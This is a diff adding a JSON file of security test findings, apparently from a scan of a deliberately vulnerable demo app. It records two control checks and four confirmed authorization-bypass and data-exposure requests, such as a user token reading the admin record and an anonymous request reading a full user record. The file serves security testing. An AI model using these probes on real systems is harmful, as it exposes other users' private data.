@@ -1,0 +1,68 @@
+[
+  {
+    "name": "control_owner",
+    "title": "Owner reads own record",
+    "method": "GET",
+    "path": "/api/v2/userinfo/admin",
+    "status": 200,
+    "expected_status": 200,
+    "confirmed": true,
+    "class": "access-control",
+    "evidence": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}"
+  },
+  {
+    "name": "bola_userinfo",
+    "title": "User token reads admin record",
+    "method": "GET",
+    "path": "/api/v2/userinfo/admin",
+    "status": 200,
+    "expected_status": 200,
+    "confirmed": true,
+    "class": "access-control",
+    "evidence": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}"
+  },
+  {
+    "name": "control_anon",
+    "title": "Anonymous request is denied",
+    "method": "GET",
+    "path": "/api/v2/userinfo/admin",
+    "status": 403,
+    "expected_status": 403,
+    "confirmed": true,
+    "class": "access-control",
+    "evidence": "{\"statusCode\":403,\"message\":\"Forbidden resource\",\"error\":\"Forbidden\"}"
+  },
+  {
+    "name": "unauth_fullinfo",
+    "title": "Anonymous full user record",
+    "method": "GET",
+    "path": "/api/users/fullinfo/admin",
+    "status": 200,
+    "expected_status": 200,
+    "confirmed": true,
+    "class": "exposure",
+    "evidence": "{\"createdAt\":\"2026-12-09T08:02:43.000Z\",\"updatedAt\":\"2026-12-09T08:02:43.000Z\",\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\",\"cardNumber\":\"[REDACTED]\",\"phoneNumber\":\"[REDACTED]\"}"
+  },
+  {
+    "name": "bola_adminpermission",
+    "title": "User reads admin permission flag",
+    "method": "GET",
+    "path": "/api/users/one/admin/adminpermission",
+    "status": 200,
+    "expected_status": 200,
+    "confirmed": true,
+    "class": "access-control",
+    "evidence": "{\"isAdmin\":true}"
+  },
+  {
+    "name": "bola_user_by_id",
+    "title": "User reads admin by numeric id",
+    "method": "GET",
+    "path": "/api/users/id/1",
+    "status": 200,
+    "expected_status": 200,
+    "confirmed": true,
+    "class": "access-control",
+    "evidence": "{\"email\":\"admin\",\"firstName\":\"admin\",\"lastName\":\"admin\",\"company\":\"Brightsec\"}"
+  }
+]
